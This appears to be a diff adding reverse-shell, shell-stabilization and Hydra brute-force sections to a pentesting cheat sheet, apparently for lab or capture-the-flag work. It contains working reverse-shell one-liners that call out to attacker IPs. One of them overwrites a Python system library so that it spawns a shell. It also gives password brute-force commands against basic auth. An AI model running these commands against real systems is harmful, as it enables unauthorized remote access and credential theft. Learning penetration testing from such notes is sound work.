@@ -7,6 +7,8 @@ Here will be some links to either external or files inside this Repo that have b
 - Useful Wordlists and other Payloads: [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/)
 - [ReverseShellGenerator](https://www.revshells.com/)
 - Executables that can be used to bypass local security restrictions: [GTFOBins](https://gtfobins.org/)
+
+
 # Reconnaissance
 ## Portscans
 First step is *always* to do proper reconnaisance.  
@@ -85,6 +87,45 @@ Usage:
 When Execution of payload is possible inside the WebApp, a Web-Shell might be the next step.  
 An example file can be found [here](./Payloads/php-web-shell.php) (needs to be edited).
 
+## Reverse Shells
+A short overview of the most common and used reverse shells.  
+More can be found (generated) using [this tool](https://www.revshells.com/).
+
+```bash
+# Reverse Shell called from bash Script (e.g. after cron execution)
+bash -i >& /dev/tcp/10.8.158.62/6666 0>&1
+
+# Python
+echo "import os;os.system(\"bash -c 'bash -i >& /dev/tcp/10.9.2.12/4444 0>&1'\")" > /usr/lib/python3.8/shutil.py
+
+# Upgrade a reverse Shell
+python -c 'import pty; pty.spawn("/bin/bash")'
+
+```
+
+## Stabilizing Reverse Shells
+```bash
+# Technique 1: Python
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+export TERM=xterm
+ctrl + z (Shell in Background schicken ) danach: stty raw -echo; fg
+# Revert
+reset
+
+# Technique 2: rlwrap
+rlwrap nc -vnlp <port>
+ctrl + z #(send Shell to Background) then: 
+stty raw -echo; fg
+
+# Technique 3: socat
+# Adjust Screen Size:
+stty -a # -> note rows and columns (own Shell)
+stty rows <number> #(in reverse shell)
+stty cols <number> #(in reverse shell)
+
+```
+
+
 # Delivery
 ## Local Python Web-Server
 During the test, when already access has been established to the target and files need to be exchanged, I highly recommend using the local python WebServer.  
@@ -99,6 +140,18 @@ wget http://<attackerIP>:8080/<desiredFilename>
 ```
 
 # Exploitation
+## Brute Force 
+### Hydra on basic auth
+```bash
+# General Syntax
+hydra -I -V -l <userName> -P <wordlist> "http-get://<target>/protected:A=BASIC:F=401"
+hydra -I -l <userName> -P <wordlist> -s 80 -f -V <target> http-get <targetDirectory>
+
+# Examples
+hydra -I -V -l bob -P /usr/share/wordlists/rockyou.txt "http-get://10.10.94.75/protected:A=BASIC:F=401"
+hydra -I -l admin -P /usr/share/wordlists/SecLists/Passwords/Common-Credentials/500-worst-passwords.txt -s 80 -f -V enum.thm http-get /labs/basic_auth
+```
+
 ## Privilege Escalation
 ### Linux
 #### LinPEAS
